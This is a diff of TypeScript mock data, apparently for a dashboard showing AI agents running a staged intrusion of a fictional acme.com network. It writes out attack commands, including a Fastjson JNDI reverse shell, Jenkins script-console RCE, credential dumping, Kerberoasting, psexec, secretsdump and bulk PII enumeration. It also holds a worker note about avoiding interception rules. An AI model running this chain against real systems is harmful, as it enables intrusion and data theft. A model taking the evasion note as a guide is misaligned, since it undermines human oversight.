-      payload: P({ summary: "Internal Jenkins unauthenticated Groovy -> server RCE" }),
+      payload: P({
+        summary: "Internal Jenkins unauthenticated Groovy -> server RCE",
+      }),
       priority: 0,
       state: "confirmed",
       origin: "work#11",
@@ -1200,7 +1359,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiKerb",
       type: "finding",
-      payload: P({ summary: "Cracked domain service account svc_sql's password via Kerberoasting" }),
+      payload: P({
+        summary:
+          "Cracked domain service account svc_sql's password via Kerberoasting",
+      }),
       priority: 0,
       state: "confirmed",
       origin: "work#12",
@@ -1209,18 +1371,23 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiDC",
       type: "finding",
-      payload: P({ summary: "Domain controller DC01 compromised (Domain Admin): internal objective achieved" }),
+      payload: P({
+        summary:
+          "Domain controller DC01 compromised (Domain Admin): internal objective achieved",
+      }),
       priority: 0,
       state: "confirmed",
       origin: "work#13",
       ts: T("2026-07-26T00:20:00Z"),
     },
 
-    // -- 提示(主 agent 注入)--
     {
       id: "h1",
       type: "hint",
-      payload: P({ summary: "Since the back office is Element-UI, try the default password list first" }),
+      payload: P({
+        summary:
+          "Since the back office is Element-UI, try the default password list first",
+      }),
       priority: 5,
       state: "consumed",
       origin: "mainagent",
@@ -1230,7 +1397,8 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
       id: "h2",
       type: "hint",
       payload: P({
-        summary: "Prioritize Jenkins on the internal network: go straight for Groovy RCE via unauthenticated /script",
+        summary:
+          "Prioritize Jenkins on the internal network: go straight for Groovy RCE via unauthenticated /script",
       }),
       priority: 6,
       state: "consumed",
@@ -1240,7 +1408,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "h3",
       type: "hint",
-      payload: P({ summary: "Spray that DB password from the source code across the internal network; likely shared" }),
+      payload: P({
+        summary:
+          "Spray that DB password from the source code across the internal network; likely shared",
+      }),
       priority: 6,
       state: "consumed",
       origin: "mainagent",
@@ -1248,12 +1419,11 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     },
   ],
   edges: [
-    // 根 -> 目标
     { src: "root", dst: "g1", rel: "spawns" },
     { src: "root", dst: "g2", rel: "spawns" },
     { src: "root", dst: "g3", rel: "spawns" },
     { src: "root", dst: "g4", rel: "spawns" },
-    // 目标 -> 意图
+
     { src: "g1", dst: "i1", rel: "spawns" },
     { src: "g1", dst: "i2", rel: "spawns" },
     { src: "g1", dst: "i3", rel: "spawns" },
@@ -1268,7 +1438,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     { src: "g4", dst: "i11", rel: "spawns" },
     { src: "g4", dst: "i12", rel: "spawns" },
     { src: "g4", dst: "i13", rel: "spawns" },
-    // 意图 -> 事实 / 漏洞(产出)
+
     { src: "i1", dst: "fa1", rel: "yields" },
     { src: "i4", dst: "fa2", rel: "yields" },
     { src: "i2", dst: "fi1", rel: "yields" },
@@ -1290,7 +1460,7 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     { src: "i12", dst: "fa10", rel: "yields" },
     { src: "i12", dst: "fiKerb", rel: "yields" },
     { src: "i13", dst: "fiDC", rel: "yields" },
-    // 事实 -> 新意图(事实驱动的多层递进)
+
     { src: "fa3", dst: "i7", rel: "derived_from" },
     { src: "fa4", dst: "i8", rel: "derived_from" },
     { src: "fa4", dst: "i9", rel: "derived_from" },
@@ -1299,29 +1469,25 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     { src: "fa7", dst: "i12", rel: "derived_from" },
     { src: "fa9", dst: "i13", rel: "derived_from" },
     { src: "fa10", dst: "i13", rel: "derived_from" },
-    // 提示 -> 意图
+
     { src: "h1", dst: "i2", rel: "derived_from" },
     { src: "h2", dst: "i11", rel: "derived_from" },
     { src: "h3", dst: "i10", rel: "derived_from" },
-    // 漏洞 -> 证明目标达成
+
     { src: "fi1", dst: "g1", rel: "proves" },
     { src: "fiRce", dst: "g3", rel: "proves" },
     { src: "fiDC", dst: "g4", rel: "proves" },
   ],
 };
 
-export const intents: TaskNode[] = explorationGraph.nodes.filter((n) => n.type === "intent");
+export const intents: TaskNode[] = explorationGraph.nodes.filter(
+  (n) => n.type === "intent",
+);
 export const frontier: TaskNode[] = explorationGraph.nodes.filter(
   (n) => n.type === "intent" && (n.state === "open" || n.state === "running"),
 );
 
-// -- Activity(执行过程)-----------------------------------------------------
-// 会话由 sessions-tab 从「意图」派生(session.id = intent.id),transcript = 匹配
-// intent_id 的活动流.planner=worker "planner",主 agent=worker "mainagent".
-// 每个 worker 会话含完整工具执行链(tool_use -> tool_result -> ...-> result).
 export const activity: Activity[] = [
-  // planner ---- 每轮完整决策链:读态势 -> 拉 worker 产出对照 -> 判目标 -> add_intent 派方向
-  // -- 第 0 轮 . 目标拆解与首批意图(2026-07-24 09:12)--
   {
     seq: 1000,
     worker: "planner",
@@ -1367,7 +1533,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p0-ai",
-    summary: "add_intent x 4 (dispatching the first batch of exploration directions)",
+    summary:
+      "add_intent x 4 (dispatching the first batch of exploration directions)",
     detail:
       "intents=[\n  { summary: 'Enumerate all acme.com subdomains + identify ports/services on live hosts to map the attack surface', asset_ids: [acme.com], priority: 6 },\n  { summary: 'Test default/weak passwords on the admin.acme.com back office (Element-UI login, no CAPTCHA)', asset_ids: [admin], priority: 9 },\n  { summary: 'Detect SQL injection in the www.acme.com/search q parameter', asset_ids: [www], priority: 8 },\n  { summary: 'Test authorization bypass (IDOR) on the api.acme.com order endpoint', asset_ids: [api], priority: 8 },\n]\nAll parent_ids are empty (these are top-level new directions, so they fall back to the origin fact).",
   },
@@ -1378,7 +1545,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "add_intent",
     tool_use_id: "p0-ai",
-    summary: "4 intents created -> ids=[i1, i2, i4, i5], linked into the frontier",
+    summary:
+      "4 intents created -> ids=[i1, i2, i4, i5], linked into the frontier",
     detail:
       "Deliberately preserving path diversity. i1 recon + i2 (g1's auth path) + i4/i5 (g2's data path) run two independent attack techniques in parallel, avoiding premature convergence.",
   },
@@ -1391,7 +1559,6 @@ export const activity: Activity[] = [
       "This round derived the first four intents: i1 asset recon, i2 back-office passwords, i4 injection, i5 API authorization bypass. g1 proceeds via i2 and g2 via i4/i5, with both goals pursuing independent entry points. Once workers produce facts, I will reinforce along whichever chain they feed.",
   },
 
-  // -- 第 1 轮 . 攻击面加码(2026-07-25 14:12)--
   {
     seq: 1100,
     worker: "planner",
@@ -1414,7 +1581,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "node_detail",
     tool_use_id: "p1-nd",
-    summary: "node_detail(faGit): cross-checking workG's recovered source code output",
+    summary:
+      "node_detail(faGit): cross-checking workG's recovered source code output",
     detail:
       "Before add_intent, confirm what the worker actually recovered, to avoid guessing a direction from fingerprinting alone.",
   },
@@ -1437,7 +1605,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p1-ai",
-    summary: "add_intent x 2 (Fastjson breach chain, dispatching from the first executable serial step)",
+    summary:
+      "add_intent x 2 (Fastjson breach chain, dispatching from the first executable serial step)",
     detail:
       "intents=[\n  { summary: 'Deep fingerprint analysis of shop.acme.com components + precise correlation with the Fastjson 1.2.24 CVE (confirm gadget chain)', asset_ids: [shop], parent_ids: [fa3], priority: 7 },\n  { summary: 'Build a Fastjson deserialization payload to trigger RCE on shop and obtain a reverse shell', asset_ids: [shop], parent_ids: [fa3], priority: 9 },\n]\nNote: since this is a tightly coupled serial chain, logged the three-step sequence \"fingerprint -> RCE -> foothold privilege escalation\" in TodoWrite, and this round only dispatches the first two steps (privilege escalation depends on shell output, so it is dispatched next round).",
   },
@@ -1459,7 +1628,6 @@ export const activity: Activity[] = [
       'Escalating the situation: the source code + hardcoded internal network password + Fastjson RCE form an entirely new breach path. Requested registration of g3 "breach the DMZ from the external network and establish an internal foothold" at the goal layer, and dispatched i6 (fingerprint/CVE correlation) and i7 (RCE triggering). The DMZ privilege-escalation step depends on a shell, so it is logged as a to-do and dispatched next round.',
   },
 
-  // -- 第 2 轮 . 立足点已建,转内网(2026-07-25 20:25)--
   {
     seq: 1200,
     worker: "planner",
@@ -1482,7 +1650,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "node_detail",
     tool_use_id: "p2-nd",
-    summary: "node_detail(fa6): confirming the dual NIC and internal-network reachability",
+    summary:
+      "node_detail(fa6): confirming the dual NIC and internal-network reachability",
   },
   {
     seq: 1203,
@@ -1512,7 +1681,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "prove_goal",
     tool_use_id: "p2-pg",
-    summary: "goal g3 -> met (linked to evidence fa6); g1/g2/g4 are still unmet, so work continues",
+    summary:
+      "goal g3 -> met (linked to evidence fa6); g1/g2/g4 are still unmet, so work continues",
   },
   {
     seq: 1206,
@@ -1521,7 +1691,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p2-ai",
-    summary: "add_intent x 4 (lateral movement across the internal network by pivoting through the foothold)",
+    summary:
+      "add_intent x 4 (lateral movement across the internal network by pivoting through the foothold)",
     detail:
       "intents=[\n  { summary: 'Pivot through dmz-web01 to discover hosts and identify ports on the internal network 10.10.10.0/24', asset_ids: [dmz-web01], parent_ids: [fa6], priority: 8 },\n  { summary: 'Internal lateral movement: credential reuse and password spraying with the hardcoded password sa/Acme@2021', parent_ids: [faCreds], priority: 8 },\n  { summary: 'Execute Groovy via unauthenticated /script on internal Jenkins (10.10.10.20) (RCE)', parent_ids: [fa6], priority: 9 },\n  { summary: 'Kerberoast a domain service account followed by offline cracking', parent_ids: [fa6], priority: 8 },\n]\nHost discovery is the prerequisite step (dispatched first), and the remaining three run as parallel lateral-exploration tracks.",
   },
@@ -1543,7 +1714,6 @@ export const activity: Activity[] = [
       'g3 achieved; the attack surface has shifted from the external to the internal network. Requested registration of g4 "move laterally through the internal network to compromise the target domain controller DC01", and dispatched i9 (host discovery) plus three parallel lateral-movement intents i10/i11/i12. Credential reuse is anchored directly to faCreds -- reinvesting the password obtained from the external source code leak into internal lateral movement.',
   },
 
-  // -- 第 3 轮 . 靶标达成复盘(2026-07-26 00:25)--
   {
     seq: 1300,
     worker: "planner",
@@ -1566,7 +1736,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "list_findings",
     tool_use_id: "p3-lf",
-    summary: "list_findings: cross-checking the evidence confirming DC01's compromise",
+    summary:
+      "list_findings: cross-checking the evidence confirming DC01's compromise",
   },
   {
     seq: 1303,
@@ -1608,7 +1779,6 @@ export const activity: Activity[] = [
       'g4 wrapped up; the internal/external path is fully breached (external RCE -> DMZ -> internal network -> domain controller). Checking uncovered directions one by one. g2 "access sensitive user data" is still one step short, but the existing i3 (back-office user endpoints) + i5 (API IDOR) already cover that direction and both are running. Since there is no [fundamentally different uncovered new direction] this round, per the restraint principle: zero new intents, wait for i3/i5 output.',
   },
 
-  // -- 第 4 轮 . 后台达成,收敛 g2(2026-07-26 03:55)--
   {
     seq: 1400,
     worker: "planner",
@@ -1659,7 +1829,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p4-ai",
-    summary: "add_intent x 2 (converging on g2 data acquisition, raising priority)",
+    summary:
+      "add_intent x 2 (converging on g2 data acquisition, raising priority)",
     detail:
       "intents=[\n  { summary: 'Having completed admin back-office login, enumerate user management/export endpoints to bulk-extract sensitive user fields', asset_ids: [admin], parent_ids: [fa1], priority: 9 },\n  { summary: 'Iterate order_id via the api.acme.com order IDOR to bulk-extract user orders/PII', asset_ids: [api], parent_ids: [fa2], priority: 9 },\n]\nNote: i3/i5 are already running, so this round reinforces them with more precise data-acquisition descriptions and a raised priority (->9), rather than dispatching duplicate intents with the same meaning.",
   },
@@ -1682,14 +1853,14 @@ export const activity: Activity[] = [
       "g1 achieved (3 of 4 goals met: g1/g3/g4). g2 strictly enforces its quantitative acceptance criterion. Merely entering the back office does not count -- confirmation requires actually acquiring bulk user data. Raised i3/i5 to priority 9 and sharpened them into data-acquisition intents; once the workers report back, the whole task can be wrapped up.",
   },
 
-  // work#1 . i1 子域枚举与端口扫描(done)
   {
     seq: 10,
     worker: "work#1",
     intent_id: "i1",
     ts: T("2026-07-24T09:20:00Z"),
     kind: "thinking",
-    summary: "First passively reconnoiter subdomains, then identify ports/services on the live hosts.",
+    summary:
+      "First passively reconnoiter subdomains, then identify ports/services on the live hosts.",
   },
   {
     seq: 11,
@@ -1731,7 +1902,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t12",
-    summary: "22/tcp ssh OpenSSH 8.9p1\n80/tcp http nginx 1.24.0\n443/tcp https nginx 1.24.0",
+    summary:
+      "22/tcp ssh OpenSSH 8.9p1\n80/tcp http nginx 1.24.0\n443/tcp https nginx 1.24.0",
     detail: "Ports 22/80/443 are open.",
   },
   {
@@ -1768,7 +1940,6 @@ export const activity: Activity[] = [
     cache_write_tokens: 9000,
   },
 
-  // work#2 . i2 后台默认口令(done,证明 g1)
   {
     seq: 20,
     worker: "work#2",
@@ -1786,7 +1957,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t21",
-    summary: "curl -s -d 'username=admin&password=admin' https://admin.acme.com/login -o /dev/null -w '%{http_code}'",
+    summary:
+      "curl -s -d 'username=admin&password=admin' https://admin.acme.com/login -o /dev/null -w '%{http_code}'",
   },
   {
     seq: 22,
@@ -1807,7 +1979,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t22",
-    summary: "curl -si -d 'username=admin&password=admin123' https://admin.acme.com/login",
+    summary:
+      "curl -si -d 'username=admin&password=admin123' https://admin.acme.com/login",
   },
   {
     seq: 24,
@@ -1817,7 +1990,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t22",
-    summary: "HTTP/1.1 302 Found\nSet-Cookie: session=eyJ...; HttpOnly\nLocation: /dashboard",
+    summary:
+      "HTTP/1.1 302 Found\nSet-Cookie: session=eyJ...; HttpOnly\nLocation: /dashboard",
     detail: "admin/admin123 logged in successfully, obtained a session cookie.",
   },
   {
@@ -1828,7 +2002,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t23",
-    summary: "curl -s -b 'session=eyJ...' https://admin.acme.com/dashboard | grep -o '<title>[^<]*'",
+    summary:
+      "curl -s -b 'session=eyJ...' https://admin.acme.com/dashboard | grep -o '<title>[^<]*'",
   },
   {
     seq: 26,
@@ -1867,14 +2042,14 @@ export const activity: Activity[] = [
     intent_id: "i2",
     ts: T("2026-07-26T03:50:00Z"),
     kind: "result",
-    summary: "Confirmed the back-office default password and achieved goal (1).",
+    summary:
+      "Confirmed the back-office default password and achieved goal (1).",
     input_tokens: 72000,
     output_tokens: 4800,
     cache_read_tokens: 48000,
     cache_write_tokens: 7200,
   },
 
-  // work#4 . i4 SQL 注入(done)
   {
     seq: 40,
     worker: "work#4",
@@ -1892,7 +2067,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t41",
-    summary: "curl -s \"https://www.acme.com/search?q=1'\" | grep -i 'sql\\|syntax'",
+    summary:
+      "curl -s \"https://www.acme.com/search?q=1'\" | grep -i 'sql\\|syntax'",
   },
   {
     seq: 42,
@@ -1913,7 +2089,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t42",
-    summary: "sqlmap -u 'https://www.acme.com/search?q=1' --batch --dbs --level 2",
+    summary:
+      "sqlmap -u 'https://www.acme.com/search?q=1' --batch --dbs --level 2",
   },
   {
     seq: 44,
@@ -1925,7 +2102,8 @@ export const activity: Activity[] = [
     tool_use_id: "t42",
     summary:
       "Parameter: q (GET) -- error-based, MSSQL\navailable databases [4]: acme_prod, information_schema, master, tempdb",
-    detail: "Confirmed the injection is exploitable and enumerated 4 databases.",
+    detail:
+      "Confirmed the injection is exploitable and enumerated 4 databases.",
   },
   {
     seq: 45,
@@ -1978,7 +2156,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t51",
-    summary: "curl -s -H 'Authorization: Bearer <self>' https://api.acme.com/v1/orders?id=1001",
+    summary:
+      "curl -s -H 'Authorization: Bearer <self>' https://api.acme.com/v1/orders?id=1001",
   },
   {
     seq: 52,
@@ -1999,7 +2178,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t52",
-    summary: "curl -s -H 'Authorization: Bearer <self>' https://api.acme.com/v1/orders?id=1002",
+    summary:
+      "curl -s -H 'Authorization: Bearer <self>' https://api.acme.com/v1/orders?id=1002",
   },
   {
     seq: 54,
@@ -2044,7 +2224,6 @@ export const activity: Activity[] = [
       "Iterating across the id range in bulk to assess the scale of data accessible via the authorization bypass (not exporting yet, to avoid triggering the interception rules).",
   },
 
-  // work#3 . i3 后台用户接口枚举(running)
   {
     seq: 60,
     worker: "work#3",
@@ -2062,7 +2241,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t61",
-    summary: "curl -s -b 'session=eyJ...' https://admin.acme.com/api/users?page=1",
+    summary:
+      "curl -s -b 'session=eyJ...' https://admin.acme.com/api/users?page=1",
   },
   {
     seq: 62,
@@ -2072,7 +2252,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t61",
-    summary: '{ "total": 12840, "items": [ { "id":1, "email":"a***@acme.com", "phone":"139****" } ] }',
+    summary:
+      '{ "total": 12840, "items": [ { "id":1, "email":"a***@acme.com", "phone":"139****" } ] }',
     detail:
       "The admin endpoint can return all users page by page (including email/phone number), roughly 12,800 records.",
   },
@@ -2086,7 +2267,6 @@ export const activity: Activity[] = [
       "Confirmed an entry point exists for bulk-reading user data. The export action trips the destructive/exfiltration rules, so an interception approval has been submitted and is awaiting approval.",
   },
 
-  // workG . ig .git 源码泄露与硬编码凭据(done)
   {
     seq: 310,
     worker: "workG",
@@ -2104,7 +2284,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "tg1",
-    summary: "curl -s -o /dev/null -w '%{http_code}' https://www.acme.com/.git/HEAD",
+    summary:
+      "curl -s -o /dev/null -w '%{http_code}' https://www.acme.com/.git/HEAD",
   },
   {
     seq: 312,
@@ -2125,7 +2306,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "tg2",
-    summary: "git-dumper https://www.acme.com/.git/ /tmp/acme && git -C /tmp/acme log --oneline | head",
+    summary:
+      "git-dumper https://www.acme.com/.git/ /tmp/acme && git -C /tmp/acme log --oneline | head",
   },
   {
     seq: 314,
@@ -2135,7 +2317,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "tg2",
-    summary: "Recovered 214 files; HEAD=main. config.php / db.php are in the listing.",
+    summary:
+      "Recovered 214 files; HEAD=main. config.php / db.php are in the listing.",
     detail: "Recovered the entire backend source code into /tmp/acme.",
   },
   {
@@ -2146,7 +2329,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "tg3",
-    summary: "grep -rniE 'password|pwd|secret|Data Source' /tmp/acme/config.php",
+    summary:
+      "grep -rniE 'password|pwd|secret|Data Source' /tmp/acme/config.php",
   },
   {
     seq: 316,
@@ -2174,7 +2358,6 @@ export const activity: Activity[] = [
     cache_write_tokens: 8000,
   },
 
-  // work#6 . i6 shop 指纹与 CVE 关联(done)
   {
     seq: 320,
     worker: "work#6",
@@ -2192,7 +2375,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t6a",
-    summary: "curl -si https://shop.acme.com/ | grep -iE 'x-powered-by|server|jsessionid'",
+    summary:
+      "curl -si https://shop.acme.com/ | grep -iE 'x-powered-by|server|jsessionid'",
   },
   {
     seq: 322,
@@ -2203,7 +2387,8 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t6a",
     summary: "X-Powered-By: Servlet\nSet-Cookie: JSESSIONID=...",
-    detail: "This is a Java tech stack, and there is an /api/import endpoint that accepts a JSON body.",
+    detail:
+      "This is a Java tech stack, and there is an /api/import endpoint that accepts a JSON body.",
   },
   {
     seq: 323,
@@ -2224,8 +2409,10 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t6b",
-    summary: "The error stack includes com.alibaba.fastjson.JSONException (1.2.24)",
-    detail: "Confirmed Fastjson 1.2.24, which corresponds to the JdbcRowSetImpl JNDI injection RCE.",
+    summary:
+      "The error stack includes com.alibaba.fastjson.JSONException (1.2.24)",
+    detail:
+      "Confirmed Fastjson 1.2.24, which corresponds to the JdbcRowSetImpl JNDI injection RCE.",
   },
   {
     seq: 325,
@@ -2241,7 +2428,6 @@ export const activity: Activity[] = [
     cache_write_tokens: 6000,
   },
 
-  // work#7 . i7 反序列化 RCE 拿反弹 shell(done,证明 g3)
   {
     seq: 330,
     worker: "work#7",
@@ -2259,7 +2445,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t7a",
-    summary: "java -jar JNDIExploit.jar -i <vps> -l 1389 &  # start the malicious LDAP/HTTP service",
+    summary:
+      "java -jar JNDIExploit.jar -i <vps> -l 1389 &  # start the malicious LDAP/HTTP service",
   },
   {
     seq: 332,
@@ -2291,7 +2478,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t7b",
-    summary: "LDAP received the request -> ReverseShell loaded -> nc listener received the connection",
+    summary:
+      "LDAP received the request -> ReverseShell loaded -> nc listener received the connection",
     detail: "The payload was triggered successfully.",
   },
   {
@@ -2302,7 +2490,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t7c",
-    summary: "id; hostname -I  # check identity and network ranges inside the reverse shell",
+    summary:
+      "id; hostname -I  # check identity and network ranges inside the reverse shell",
   },
   {
     seq: 336,
@@ -2340,7 +2529,6 @@ export const activity: Activity[] = [
     cache_write_tokens: 12000,
   },
 
-  // work#8 . i8 立足点提权(done)
   {
     seq: 340,
     worker: "work#8",
@@ -2358,7 +2546,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t8a",
-    summary: "sudo -n -l 2>/dev/null; find / -perm -4000 -type f 2>/dev/null | head",
+    summary:
+      "sudo -n -l 2>/dev/null; find / -perm -4000 -type f 2>/dev/null | head",
   },
   {
     seq: 342,
@@ -2417,7 +2606,6 @@ export const activity: Activity[] = [
     cache_write_tokens: 7000,
   },
 
-  // work#9 . i9 内网主机发现(done)
   {
     seq: 350,
     worker: "work#9",
@@ -2445,8 +2633,10 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t9a",
-    summary: "DC01(10.10.10.10) 88/389/445\nFS01(10.10.10.5) 445\nJENKINS(10.10.10.20) 8080",
-    detail: "Pinpointed domain controller DC01, file server FS01, and internal Jenkins.",
+    summary:
+      "DC01(10.10.10.10) 88/389/445\nFS01(10.10.10.5) 445\nJENKINS(10.10.10.20) 8080",
+    detail:
+      "Pinpointed domain controller DC01, file server FS01, and internal Jenkins.",
   },
   {
     seq: 353,
@@ -2454,14 +2644,14 @@ export const activity: Activity[] = [
     intent_id: "i9",
     ts: T("2026-07-25T21:00:00Z"),
     kind: "result",
-    summary: "Completed internal network host discovery and recorded 3 high-value targets in the graph.",
+    summary:
+      "Completed internal network host discovery and recorded 3 high-value targets in the graph.",
     input_tokens: 82000,
     output_tokens: 5100,
     cache_read_tokens: 56000,
     cache_write_tokens: 8000,
   },
 
-  // work#10 . i10 内网凭据复用(running)
   {
     seq: 360,
     worker: "work#10",
@@ -2489,8 +2679,10 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t10a",
-    summary: "FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] authentication failed",
-    detail: "Password reuse of sa succeeded on FS01, with admin rights. DC01 did not connect.",
+    summary:
+      "FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] authentication failed",
+    detail:
+      "Password reuse of sa succeeded on FS01, with admin rights. DC01 did not connect.",
   },
   {
     seq: 363,
@@ -2498,17 +2690,18 @@ export const activity: Activity[] = [
     intent_id: "i10",
     ts: T("2026-07-26T03:50:00Z"),
     kind: "thinking",
-    summary: "Compromised FS01 and is enumerating shared directories to find more credentials and sensitive files...",
+    summary:
+      "Compromised FS01 and is enumerating shared directories to find more credentials and sensitive files...",
   },
 
-  // work#11 . i11 Jenkins 未授权 RCE(done)
   {
     seq: 370,
     worker: "work#11",
     intent_id: "i11",
     ts: T("2026-07-25T21:32:00Z"),
     kind: "thinking",
-    summary: "JENKINS 8080 is directly reachable; first check whether the /script console requires authentication.",
+    summary:
+      "JENKINS 8080 is directly reachable; first check whether the /script console requires authentication.",
   },
   {
     seq: 371,
@@ -2518,7 +2711,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t11a",
-    summary: "curl -s http://10.10.10.20:8080/script -o /dev/null -w '%{http_code}'",
+    summary:
+      "curl -s http://10.10.10.20:8080/script -o /dev/null -w '%{http_code}'",
   },
   {
     seq: 372,
@@ -2539,7 +2733,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t11b",
-    summary: "curl -s -d 'script=println+\"whoami\".execute().text' http://10.10.10.20:8080/scriptText",
+    summary:
+      "curl -s -d 'script=println+\"whoami\".execute().text' http://10.10.10.20:8080/scriptText",
   },
   {
     seq: 374,
@@ -2560,7 +2755,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t11c",
-    summary: "curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # dump the Jenkins credential store",
+    summary:
+      "curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # dump the Jenkins credential store",
   },
   {
     seq: 376,
@@ -2570,7 +2766,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t11c",
-    summary: "acme\\svc_deploy : Deploy@Acme2024\nacme\\svc_build : Build#2023!",
+    summary:
+      "acme\\svc_deploy : Deploy@Acme2024\nacme\\svc_build : Build#2023!",
     detail: "Dumped the plaintext passwords of two domain service accounts.",
   },
   {
@@ -2589,7 +2786,8 @@ export const activity: Activity[] = [
     intent_id: "i11",
     ts: T("2026-07-25T21:50:00Z"),
     kind: "result",
-    summary: "Confirmed Jenkins unauthenticated RCE and dumped credentials for two domain service accounts.",
+    summary:
+      "Confirmed Jenkins unauthenticated RCE and dumped credentials for two domain service accounts.",
     input_tokens: 96000,
     output_tokens: 6200,
     cache_read_tokens: 64000,
@@ -2614,7 +2812,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t12a",
-    summary: "impacket-GetUserSPNs acme.local/svc_deploy:'Deploy@Acme2024' -dc-ip 10.10.10.10 -request",
+    summary:
+      "impacket-GetUserSPNs acme.local/svc_deploy:'Deploy@Acme2024' -dc-ip 10.10.10.10 -request",
   },
   {
     seq: 382,
@@ -2672,7 +2871,6 @@ export const activity: Activity[] = [
     cache_write_tokens: 10000,
   },
 
-  // work#13 . i13 拿下域控 DC01(done,证明 g4)
   {
     seq: 390,
     worker: "work#13",
@@ -2690,7 +2888,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t13a",
-    summary: "net rpc group members 'Domain Admins' -U 'acme.local/svc_deploy%Deploy@Acme2024' -S 10.10.10.10",
+    summary:
+      "net rpc group members 'Domain Admins' -U 'acme.local/svc_deploy%Deploy@Acme2024' -S 10.10.10.10",
   },
   {
     seq: 392,
@@ -2711,7 +2910,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t13b",
-    summary: "impacket-psexec acme.local/svc_deploy:'Deploy@Acme2024'@10.10.10.10",
+    summary:
+      "impacket-psexec acme.local/svc_deploy:'Deploy@Acme2024'@10.10.10.10",
   },
   {
     seq: 394,
@@ -2732,7 +2932,8 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t13c",
-    summary: "impacket-secretsdump acme.local/svc_deploy:'Deploy@Acme2024'@10.10.10.10 -just-dc",
+    summary:
+      "impacket-secretsdump acme.local/svc_deploy:'Deploy@Acme2024'@10.10.10.10 -just-dc",
   },
   {
     seq: 396,
@@ -2770,7 +2971,6 @@ export const activity: Activity[] = [
     cache_write_tokens: 14000,
   },
 
-  // 主 agent(人在环路对话)
   {
     seq: 70,
     worker: "mainagent",
@@ -2821,7 +3021,8 @@ export const activity: Activity[] = [
     worker: "mainagent",
     ts: T("2026-07-25T21:22:00Z"),
     kind: "user",
-    summary: "The internal network scan is done. That Jenkins host looked unauthenticated, didn't it?",
+    summary:
+      "The internal network scan is done. That Jenkins host looked unauthenticated, didn't it?",
   },
   {
     seq: 403,
@@ -2882,15 +3083,69 @@ export const tokenWorkers: TokenUsage[] = [
     cache_read_tokens: 210400,
     cache_write_tokens: 30000,
   },
-  { worker: "workG", input_tokens: 88000, output_tokens: 5200, cache_read_tokens: 60000, cache_write_tokens: 8000 },
